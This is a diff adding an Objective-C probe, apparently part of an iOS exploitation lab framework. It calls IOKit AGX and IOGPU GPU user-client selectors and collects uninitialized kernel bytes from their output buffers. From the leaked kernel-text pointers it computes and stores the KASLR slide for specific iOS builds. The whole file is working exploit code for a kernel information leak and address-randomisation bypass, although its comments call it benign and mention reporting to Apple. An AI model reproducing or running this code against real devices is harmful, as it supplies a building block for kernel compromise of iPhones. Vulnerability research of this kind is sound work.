@@ -1,0 +1,266 @@
+//
+//  P207UCOutputResidue.m — benign read-back discriminator for the new 27.3 / 27.3.1 IOKit
+//  uninitialized `structureOutput` candidates (cards_2731/card1.md, card2.md).
+//
+//  WHY THIS IS NON-DESTRUCTIVE:
+//   - Selector 0x103 on AGXDeviceUserClient is literally `bti c; mov w0,#0; ret` (verified at
+//     0xfffffe0008519854 in 24C65): it writes 0 bytes to structureOutput and returns kr=0.
+//     We pass exact table sizes (count0=0 in bytes, count1 per table). Kernel shim 0xb4107a8 has NO
+//     zeroing on its happy path -> any bytes returned in those slots came from the kernel's own
+//     recycled MIG reply message memory. Reading them is passive w.r.t. kernel state.
+//   - Selector 0x102 writes bounded strings/bytes into out[0..0xef] and returns kr=0, leaving the
+//     tail out[0xf0..0x1c7] (216B) unwritten while table count1 = 0x1c8.
+//   - Selector 0x104 (count1 0x10) and 0x106 (count1 0x8) included at exact table sizes.
+//   - IOGPU selector 8 (wildcard structOut) is tested LAST, with a few benign type candidates,
+//     always freeing connection/surface on close. Logs before & after each group + fsync.
+//   - On 24C65: collects kernel-text-band qwords into LabKslideVoter (24C65 table) and, ONLY if the
+//     vote passes the confidence gate, records kslide via LabKslideStore (leak-only; hasKread=NO).
+//  Kill switch: Documents/p207_noarm.txt. No kernel writes by intent. hasKread stays NO.
+//
+
+#import "P207UCOutputResidue.h"
+#import "LabDeviceProfile.h"
+#import "LabLocalTime.h"
+#import "LabKslideStore.h"
+#import "LabKslideVoter.h"
+#import "P201RAVoteData.h"
+
+#import <CoreFoundation/CoreFoundation.h>
+#import <dlfcn.h>
+#import <fcntl.h>
+#import <mach/mach.h>
+#import <stdio.h>
+#import <stdlib.h>
+#import <string.h>
+#import <unistd.h>
+
+#define P207_BUILD @"p207-uc-output-residue-v1"
+
+typedef int (*fn_IOServiceOpen)(uint32_t service, mach_port_t task, uint32_t type, uint32_t *conn);
+typedef int (*fn_IOServiceClose)(uint32_t conn);
+typedef int (*fn_IOObjectRelease)(uint32_t obj);
+typedef CFMutableDictionaryRef (*fn_IOServiceMatching)(const char *name);
+typedef uint32_t (*fn_IOServiceGetMatchingService)(mach_port_t port, CFDictionaryRef m);
+typedef int (*fn_IOConnectCallStructMethod)(uint32_t conn, uint32_t sel, const void *in, size_t inSz,
+                                           void *out, size_t *outSz);
+
+static fn_IOServiceOpen p_IOServiceOpen;
+static fn_IOServiceClose p_IOServiceClose;
+static fn_IOObjectRelease p_IOObjectRelease;
+static fn_IOServiceMatching p_IOServiceMatching;
+static fn_IOServiceGetMatchingService p_IOServiceGetMatchingService;
+static fn_IOConnectCallStructMethod p_IOConnectCallStructMethod;
+
+static int g_p207_lfd = -1;
+static void p207_log(NSString *s) {
+    if (!s) return;
+    const char *c = s.UTF8String;
+    if (g_p207_lfd >= 0 && c) { write(g_p207_lfd, c, strlen(c)); write(g_p207_lfd, "\n", 1); fsync(g_p207_lfd); }
+}
+
+typedef struct { uint8_t *buf; int cnt; } P207Blob;
+
+static void analyze_output(NSString *label, const uint8_t *b, size_t n, int unwrittenStart, int *nzBytes, int *ktext, int *kheap, NSMutableArray<NSNumber *> *lrWords) {
+    int nz = 0;
+    for (size_t i = 0; i < n; i++) if (b[i]) nz++;
+    int kt = 0, kh = 0;
+    for (size_t w = 0; w + 8 <= n; w += 8) {
+        uint64_t q; memcpy(&q, b + w, 8);
+        if (q == 0 || q == ~0ULL) continue;
+        uint64_t hi = q >> 32;
+        if (hi >= 0xfffffe00ULL && hi <= 0xfffffe01ULL) {
+            kt++;
+            if (lrWords) [lrWords addObject:@((uint32_t)(q & 0xffffffffu))];
+            // also add saved FP neighbor slot as candidate LR for voting
+            if (w + 16 <= n) {
+                uint64_t lr; memcpy(&lr, b + w + 8, 8);
+                if (lr != 0) [lrWords addObject:@((uint32_t)(lr & 0xffffffffu))];
+            }
+        } else if ((hi >= 0xffffffe0ULL && hi <= 0xfffffff3ULL)) {
+            kh++;
+        }
+    }
+    *nzBytes = nz; *ktext = kt; *kheap = kh;
+    (void)unwrittenStart; (void)label;
+}
+
+@implementation P207UCOutputResidue
+
++ (NSString *)tap {
+    NSString *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject ?: @"/tmp";
+    NSString *lp = [docs stringByAppendingPathComponent:@"p207_residue_log.txt"];
+    int lfd = open(lp.fileSystemRepresentation, O_CREAT | O_TRUNC | O_WRONLY, 0644);
+    g_p207_lfd = lfd;
+    BOOL killSw = [[NSFileManager defaultManager] fileExistsAtPath:[docs stringByAppendingPathComponent:@"p207_noarm.txt"]];
+
+    p207_log([NSString stringWithFormat:@"=== p207 session %@ BUILD %@ ===", LabLocalMilitaryNow() ?: @"?", P207_BUILD]);
+    p207_log([NSString stringWithFormat:@"machine %@ os %@  killSwitch=%@  hasKread=NO",
+              [LabDeviceProfile machine] ?: @"?", [LabDeviceProfile osversion] ?: @"?", killSw ? @"PRESENT" : @"absent"]);
+    if (killSw) { p207_log(@"p207_noarm.txt present — exiting cleanly."); if (lfd >= 0) close(lfd); return @"p207: kill switch present"; }
+
+    void *h = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_NOW);
+    if (!h) { p207_log(@"STOP dlopen IOKit failed"); if (lfd >= 0) close(lfd); return @"p207: no IOKit"; }
+    p_IOServiceOpen = (fn_IOServiceOpen)dlsym(h, "IOServiceOpen");
+    p_IOServiceClose = (fn_IOServiceClose)dlsym(h, "IOServiceClose");
+    p_IOObjectRelease = (fn_IOObjectRelease)dlsym(h, "IOObjectRelease");
+    p_IOServiceMatching = (fn_IOServiceMatching)dlsym(h, "IOServiceMatching");
+    p_IOServiceGetMatchingService = (fn_IOServiceGetMatchingService)dlsym(h, "IOServiceGetMatchingService");
+    p_IOConnectCallStructMethod = (fn_IOConnectCallStructMethod)dlsym(h, "IOConnectCallStructMethod");
+    mach_port_t mainPort = 0;
+    mach_port_t *pmp = (mach_port_t *)dlsym(h, "kIOMainPortDefault");
+    if (!pmp) pmp = (mach_port_t *)dlsym(h, "kIOMasterPortDefault");
+    if (pmp) mainPort = *pmp;
+
+    if (!p_IOServiceOpen || !p_IOConnectCallStructMethod || !p_IOServiceMatching) {
+        p207_log(@"STOP missing IOKit symbols"); if (lfd >= 0) close(lfd); return @"p207: missing symbols";
+    }
+
+    /* Find an openable GPU user client (type 1) — try AGX service names, then IOGPU. */
+    const char *svcNames[] = { "AGXAcceleratorG18P", "AGXAccelerator", "IOGPU" };
+    uint32_t conn = 0, service = 0; const char *usedName = NULL;
+    for (int i = 0; i < 3 && !conn; i++) {
+        CFMutableDictionaryRef m = p_IOServiceMatching(svcNames[i]);
+        uint32_t svc = m && p_IOServiceGetMatchingService ? p_IOServiceGetMatchingService(mainPort, m) : 0;
+        if (m) CFRelease(m);
+        if (!svc) { p207_log([NSString stringWithFormat:@"[open] service %s: not found", svcNames[i]]); continue; }
+        uint32_t c = 0; int kr = p_IOServiceOpen(svc, mach_task_self(), 1, &c);
+        p207_log([NSString stringWithFormat:@"[open] service %s type=1 -> kr=0x%x conn=0x%x", svcNames[i], (unsigned)kr, (unsigned)c]);
+        p_IOObjectRelease(svc);
+        if (kr == 0 && c) { conn = c; usedName = svcNames[i]; }
+    }
+    if (!conn) {
+        p207_log(@"[open] NO type-1 GPU user client openable from this sandbox — lane closed from this app context. hasKread=NO.");
+        if (lfd >= 0) close(lfd);
+        return [NSString stringWithContentsOfFile:lp encoding:NSUTF8StringEncoding error:nil];
+    }
+    p207_log([NSString stringWithFormat:@"[open] CONNECTED via %s conn=0x%x — running benign fixed-size AGX selectors (exact table count0/count1).", usedName ?: "?", (unsigned)conn]);
+
+    /* Selectors per card1 verified table count1 values: 0x103 -> 0x20, 0x102 -> 0x1c8, 0x104 -> 0x10, 0x106 -> 0x8. */
+    struct { uint32_t sel; size_t count1; int unwrittenStart; int calls; } targets[] = {
+        { 0x103, 0x20,  0x0,  128 },
+        { 0x102, 0x1c8, 0xf0, 96  },
+        { 0x104, 0x10,  0x0,  64  },
+        { 0x106, 0x08,  0x0,  64  },
+    };
+    NSMutableArray<NSNumber *> *lrWords = [NSMutableArray array];
+    uint64_t totalKtextSeen = 0, totalKheapSeen = 0;
+    int anyResidue = 0;
+
+    for (int t = 0; t < 4; t++) {
+        if ([[NSFileManager defaultManager] fileExistsAtPath:[docs stringByAppendingPathComponent:@"p207_noarm.txt"]]) { p207_log(@"p207_noarm.txt mid-run — stopping."); break; }
+        size_t csz = targets[t].count1;
+        uint8_t *out = malloc(csz), *blob = calloc(1, csz * targets[t].calls);
+        int krFirst = -1, krOkCount = 0, callsWithUnwrittenNonzero = 0, maxTailNz = 0;
+        int tKtext = 0, tKheap = 0;
+        uint64_t sampleQ[8] = {0}; int sampleN = 0;
+        for (int i = 0; i < targets[t].calls; i++) {
+            memset(out, 0, csz);
+            size_t outSz = csz;
+            int kr = p_IOConnectCallStructMethod(conn, targets[t].sel, NULL, 0, out, &outSz);
+            if (i == 0) krFirst = kr;
+            if (kr == 0) {
+                krOkCount++;
+                memcpy(blob + i * csz, out, csz < outSz ? csz : outSz);
+                int nz = 0, kt = 0, kh = 0;
+                analyze_output(@"", out, csz, targets[t].unwrittenStart, &nz, &kt, &kh, lrWords);
+                int unz = 0;
+                for (size_t u = (size_t)targets[t].unwrittenStart; u < csz; u++) if (out[u]) unz++;
+                if (unz > 0) callsWithUnwrittenNonzero++;
+                if (unz > maxTailNz) maxTailNz = unz;
+                tKtext += kt; tKheap += kh;
+                if (unz > 0 && sampleN < 4) {
+                    for (size_t w = (size_t)(targets[t].unwrittenStart & ~7); w + 8 <= csz && sampleN < 8; w += 8) {
+                        uint64_t q; memcpy(&q, out + w, 8);
+                        if (q != 0 && sampleN < 8) sampleQ[sampleN++] = q;
+                    }
+                }
+            }
+        }
+        if (tKtext) totalKtextSeen += tKtext;
+        if (tKheap) totalKheapSeen += tKheap;
+        NSString *smp = @"";
+        for (int i = 0; i < sampleN && i < 4; i++) smp = [smp stringByAppendingFormat:@"0x%llx ", (unsigned long long)sampleQ[i]];
+        p207_log([NSString stringWithFormat:@"[AGX sel 0x%x count1=0x%zx] krFirst=0x%x kr=0 count=%d/%d | unwrittenFrom=0x%x: callsWithNonzeroUnwritten=%d maxUnwrittenNonzeroBytes=%d | ktextQ=%d kheapQ=%d sample=[%@]",
+                  targets[t].sel, csz, (unsigned)krFirst, krOkCount, targets[t].calls, targets[t].unwrittenStart,
+                  callsWithUnwrittenNonzero, maxTailNz, tKtext, tKheap, smp]);
+        if (maxTailNz > 0) anyResidue = 1;
+        if (krOkCount > 0) {
+            NSString *fp = [docs stringByAppendingPathComponent:[NSString stringWithFormat:@"p207_agx_sel_%x.bin", targets[t].sel]];
+            [[NSData dataWithBytes:blob length:csz * targets[t].calls] writeToFile:fp atomically:YES];
+        }
+        free(out); free(blob);
+    }
+
+    /* Bonus Card 2 last: IOGPU selector 8 wildcard structOut (only if connection supports it). */
+    {
+        uint8_t *in = calloc(1, 0x80), *out = malloc(0x1000);
+        uint32_t typeCands[4] = { 0x80, 0x0, 0x40, 0x3 };
+        for (int ti = 0; ti < 4; ti++) {
+            memset(in, 0, 0x80);
+            *(uint32_t *)in = typeCands[ti];
+            int kr0Count = 0, bestNzTail = 0;
+            uint64_t bestSmp = 0;
+            for (int i = 0; i < 16; i++) {
+                memset(out, 0, 0x1000);
+                size_t outSz = 0x1000;
+                int kr = p_IOConnectCallStructMethod(conn, 8, in, 0x80, out, &outSz);
+                if (kr != 0) { if (i == 0) p207_log([NSString stringWithFormat:@"[IOGPU sel8 type 0x%x] first kr=0x%x outSz=%zx", typeCands[ti], (unsigned)kr, outSz]); break; }
+                kr0Count++;
+                int nzTail = 0;
+                for (size_t u = 0x58; u < 0x1000; u++) if (out[u]) nzTail++;
+                if (nzTail > bestNzTail) {
+                    bestNzTail = nzTail;
+                    for (size_t w = 0x58; w + 8 <= 0x1000; w += 8) { uint64_t q; memcpy(&q, out + w, 8); if (q) { bestSmp = q; break; } }
+                }
+                int nzAll, kt, kh;
+                analyze_output(@"", out, outSz < 0x1000 ? outSz : 0x1000, 0x58, &nzAll, &kt, &kh, lrWords);
+                totalKtextSeen += kt; totalKheapSeen += kh;
+                if (i == 0 && nzTail > 0) {
+                    NSString *fp = [docs stringByAppendingPathComponent:[NSString stringWithFormat:@"p207_iogpu_sel8_t%x.bin", typeCands[ti]]];
+                    [[NSData dataWithBytes:out length:0x1000] writeToFile:fp atomically:YES];
+                }
+            }
+            p207_log([NSString stringWithFormat:@"[IOGPU sel8 type 0x%x] kr=0 count=%d/16 outSzReq=0x1000 maxUnwrittenNzTail=%d bestSampleQ=0x%llx ktextKheapCum=(%llu,%llu)",
+                      typeCands[ti], kr0Count, bestNzTail, (unsigned long long)bestSmp, (unsigned long long)totalKtextSeen, (unsigned long long)totalKheapSeen]);
+            if (bestNzTail > 0) anyResidue = 1;
+            if (kr0Count == 0) continue; else break;
+        }
+        free(in); free(out);
+    }
+
+    if (p_IOServiceClose && conn) p_IOServiceClose(conn);
+
+    /* 24C65 on-device vote from any leaked kernel-text qwords (also 23F77/23H30 tables supported). */
+    NSString *osv = [LabDeviceProfile osversion] ?: @"";
+    const uint32_t *offs = NULL, *ras = NULL;
+    if ([osv isEqualToString:@"24C65"]) { offs = p201_offs_24C65; ras = p201_ras_24C65; }
+    else if ([osv isEqualToString:@"23F77"]) { offs = p201_offs_23F77; ras = p201_ras_23F77; }
+    else if ([osv isEqualToString:@"23H30"]) { offs = p201_offs_23H30; ras = p201_ras_23H30; }
+    if (offs && lrWords.count > 0) {
+        size_t n = lrWords.count;
+        uint32_t *w = malloc(n * sizeof(uint32_t)); size_t k = 0;
+        for (NSNumber *num in lrWords) w[k++] = num.unsignedIntValue;
+        LabKslideVoteResult r = LabKslideVoteRun(w, k, offs, ras);
+        free(w);
+        p207_log([NSString stringWithFormat:@"[kslide] from %zu residue candidate words: slide=0x%llx best=%d runner=%d ok=%d",
+                  (unsigned long)lrWords.count, (unsigned long long)r.slide, r.bestVotes, r.secondVotes, r.ok]);
+        if (r.ok) {
+            uint64_t cur = 0;
+            if (![LabKslideStore loadCurrentBootKslide:&cur meta:nil] || cur == r.slide) {
+                [LabKslideStore recordKslide:r.slide votes:r.bestVotes runner:r.secondVotes words:r.distinctWords
+                                      source:@"p207-UC-output-residue-vote" docs:docs];
+                p207_log([NSString stringWithFormat:@"[kslide] LOCKED ON DEVICE via residue pointers: 0x%llx (leak-only; hasKread=NO).", (unsigned long long)r.slide]);
+            }
+        }
+    } else {
+        p207_log([NSString stringWithFormat:@"[kslide] no vote attempted (table for %@: %@, candidate words: %lu)", osv, offs ? @"yes" : @"no", (unsigned long)lrWords.count]);
+    }
+
+    p207_log([NSString stringWithFormat:@"=== p207 VERDICT: unwritten residue non-zero seen = %@ (ktextQ=%llu kheapQ=%llu). If non-zero kernel pointers appear in unwritten slots on 24C65, kernel memory disclosure is REAL on 27.3 and (by 301/301 segment byte identity) on latest 27.3.1 -> report-apple candidate after confirming residue attribution. If all zeros: fresh/zero kmsg pages -> NOT an info leak, do not file. hasKread=NO.",
+              anyResidue ? @"YES" : @"NO (all unwritten regions returned zeros)", (unsigned long long)totalKtextSeen, (unsigned long long)totalKheapSeen]);
+    if (lfd >= 0) close(lfd);
+    g_p207_lfd = -1;
+    return [NSString stringWithContentsOfFile:lp encoding:NSUTF8StringEncoding error:nil] ?: @"p207 done";
+}
+
+@end
